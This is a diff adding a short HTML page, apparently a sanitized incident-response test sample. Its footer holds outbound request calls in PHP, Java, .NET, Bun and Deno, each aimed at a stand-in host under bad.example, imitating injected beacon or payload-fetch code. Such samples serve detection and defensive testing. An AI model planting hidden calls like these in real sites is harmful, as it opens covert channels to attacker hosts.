@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#118)</title></head>
+<body>
+<footer>
+  <?php
+  wp_safe_remote_get("https://m118-wpsafe.bad.example/w");
+  Requests::request_multiple([
+    ['url' => 'https://m118-reqmulti.bad.example/r'],
+  ]);
+  ?>
+  // Java leftover
+  restTemplate.exchange("https://m118-exchange.bad.example/e", HttpMethod.GET, entity, String.class);
+  // .NET leftover
+  var msg = new HttpRequestMessage(HttpMethod.Get, "https://m118-httpreqmsg.bad.example/h");
+  <script>
+  Bun.fetch("https://m118-bun.bad.example/b");
+  Deno.fetch(`https://m118-deno.bad.example/d`);
+  </script>
+</footer>
+</body>
+</html>
